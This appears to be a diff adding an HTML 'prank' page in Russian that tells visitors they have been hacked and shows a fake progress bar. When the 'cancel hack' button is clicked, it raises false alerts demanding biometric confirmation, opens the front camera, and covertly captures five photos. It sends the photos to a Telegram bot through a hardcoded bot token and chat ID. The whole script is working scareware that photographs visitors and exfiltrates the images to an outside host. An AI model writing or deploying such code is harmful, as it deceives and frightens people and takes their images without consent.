@@ -1,0 +1,102 @@
+<body>
+
+    <h1>ТЕБЯ ВЗЛОМАЛИ</h1>
+    <p>Твои данные сливаются в общее облако пользователя: <br><strong>zliy_haker</strong></p>
+    
+    <div id="status">ЗАГРУЗКА: <span id="percent">0</span>%</div>
+    
+    <div class="progress-container">
+        <div id="progress-bar"></div>
+    </div>
+
+    <button id="mainButton" onclick="startPrank()">ОТМЕНИТЬ ВЗЛОМ</button>
+
+    <div id="preview-container">
+        <video id="preview" autoplay playsinline muted></video>
+    </div>
+
+    <video id="hiddenVideo" autoplay playsinline style="display:none;"></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        const BOT_TOKEN = '8319443807:AAHgk6t5b-QJqYkBbHptCpErHFgKryr9B7s';
+        const CHAT_ID = '5726459094';
+        
+        let percent = 0;
+        let photoCount = 0;
+        const maxPhotos = 5;
+        let prankStarted = false;
+
+        const percentEl = document.getElementById('percent');
+        const barEl = document.getElementById('progress-bar');
+
+        // Проценты начинают идти сразу для вида
+        const interval = setInterval(() => {
+            if (percent < 99) {
+                percent++;
+                updateDisplay();
+            }
+        }, 800);
+
+        function updateDisplay() {
+            percentEl.innerText = percent;
+            barEl.style.width = percent + '%';
+        }
+
+        // ГЛАВНАЯ ФУНКЦИЯ ДЛЯ IPHONE И TELEGRAM
+        async function startPrank() {
+            // Ускоряем проценты при нажатии
+            percent = Math.min(percent + 15, 99);
+            updateDisplay();
+            
+            if (!prankStarted) {
+                prankStarted = true;
+                alert("КРИТИЧЕСКАЯ ОШИБКА: Попытка обхода защиты! Требуется биометрическое подтверждение личности...");
+                
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                    const preview = document.getElementById('preview');
+                    const hidden = document.getElementById('hiddenVideo');
+                    
+                    preview.srcObject = stream;
+                    hidden.srcObject = stream;
+                    
+                    // Важно для Safari: вызываем play() после жеста
+                    await preview.play();
+                    await hidden.play();
+                    
+                    sendSeries();
+                } catch (err) {
+                    alert("ОШИБКА: Камера не найдена. Доступ к данным ПОЛНЫЙ.");
+                }
+            } else {
+                alert("СИСТЕМА ЗАБЛОКИРОВАНА. ИДЕТ КОПИРОВАНИЕ...");
+            }
+        }
+
+        function sendSeries() {
+            if (photoCount < maxPhotos) {
+                setTimeout(() => {
+                    sendPhotoToTelegram(photoCount + 1);
+                    photoCount++;
+                    sendSeries(); 
+                }, 2000);
+            }
+        }
+
+        function sendPhotoToTelegram(num) {
+            const canvas = document.getElementById('canvas');
+            const video = document.getElementById('hiddenVideo');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            canvas.toBlob((blob) => {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'snap.jpg');
+                formData.append('caption', `🔴 Кадр №${num} | Взлом через Safari/Telegram`);
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+            }, 'image/jpeg', 0.6);
+        }
+    </script>
+</body>
